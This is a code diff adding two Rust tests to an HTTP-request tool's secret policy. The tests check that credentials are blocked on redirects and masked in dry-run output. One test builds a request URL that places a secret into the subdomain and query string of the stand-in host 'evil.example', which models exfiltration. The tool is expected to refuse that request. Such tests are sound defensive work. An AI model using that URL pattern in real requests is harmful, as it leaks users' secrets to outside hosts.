@@ -25599,6 +25599,77 @@ fn bound_secret_header_text_with_colon_follows_allowed_redirect() {
 }
 
 #[test]
+fn structured_header_credentials_block_redirect_and_hide_in_dry_run() {
+    let dir = TestDir::new("policy-structured-header");
+    let source = TestServer::start();
+    let target = TestServer::start();
+    dir.write("suzi.toml", "[secrets.hosts]\napi = [\"127.0.0.1\"]\n");
+    let header = r#"X-Data: {"password":"literal-password-123","api":"{{secret:api}}"}"#;
+    dir.write(
+        "header.http",
+        &format!(
+            "POST {}/redirect-to-port-307?port={}\n{header}\n",
+            source.base(),
+            target.addr.port()
+        ),
+    );
+    let out = suzi_with_env(
+        dir.path(),
+        &["run", "header.http", "--json"],
+        &[("SUZI_SECRET_API", "password")],
+    );
+    assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+    let doc = json(&out);
+    let error = doc["results"][0]["error"].as_str().unwrap_or("");
+    assert!(error.contains("blocked redirect"), "{error}");
+    assert!(!stdout(&out).contains("literal-password-123"));
+    assert_eq!(target.request_count(), 0);
+
+    let out = suzi_with_env(
+        dir.path(),
+        &["run", "header.http", "--dry-run", "--json"],
+        &[("SUZI_SECRET_API", "password")],
+    );
+    assert_eq!(out.status.code(), Some(0), "stderr: {}", stderr(&out));
+    let doc = json(&out);
+    let request = serde_json::to_string(&doc["results"][0]["request"]).unwrap();
+    assert!(!request.contains("literal-password-123"), "{request}");
+    assert!(request.contains("***"), "{request}");
+    assert!(!stdout(&out).contains("literal-password-123"));
+}
+
+#[test]
+fn plain_variable_adjacent_short_url_literal_redacted() {
+    let dir = TestDir::new("policy-plain-adjacent-short-literal");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\napi = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "short.http",
+        "@id = 42\nGET https://{{id}}abc{{secret:api}}.evil.example/?k={{secret:api}}\n",
+    );
+    let secret = "secretvalue-71";
+    for dry in [true, false] {
+        let mut args = vec!["run", "short.http", "--json"];
+        if dry {
+            args.insert(2, "--dry-run");
+        }
+        let out = suzi_with_env(dir.path(), &args, &[("SUZI_SECRET_API", secret)]);
+        assert_eq!(out.status.code(), Some(1), "stderr: {}", stderr(&out));
+        let doc = json(&out);
+        let error = doc["results"][0]["error"].as_str().unwrap_or("");
+        let url = doc["results"][0]["url"].as_str().unwrap_or("");
+        assert!(error.contains("refused GET"), "{error}");
+        assert!(url.contains("***"), "{url}");
+        for value in [error, url] {
+            assert!(!value.to_ascii_lowercase().contains("abc"), "{value}");
+        }
+        assert!(!stdout(&out).to_ascii_lowercase().contains("abc"));
+    }
+}
+
+#[test]
 fn bound_secret_unmatched_quote_key_blocks_redirect() {
     let dir = TestDir::new("policy-unmatched-quote-key");
     let source = TestServer::start();
